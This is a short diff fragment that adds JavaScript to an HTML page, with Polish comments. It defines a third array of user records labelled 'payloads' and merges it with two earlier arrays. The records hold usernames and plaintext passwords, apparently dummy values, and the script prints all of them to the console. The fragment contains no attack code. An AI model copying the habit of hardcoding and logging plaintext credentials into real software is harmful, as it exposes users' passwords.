+        // Moduł 3 payloads (dodane)
+        const module3Payloads = [
+            {user_id: 'user_007', username: 'david', password: 'cool2024'},
+            {user_id: 'user_008', username: 'emma', password: 'hello123'},
+            {user_id: 'user_009', username: 'frank', password: 'testpass'}
+        ];
+
+        // Połącz wszystkie payloads
+        const allPayloads = [...module1Payloads, ...module2Payloads, ...module3Payloads];
+
+        console.log('All payloads added:', JSON.stringify(allPayloads));
+    </script>
+</body>
+</html>
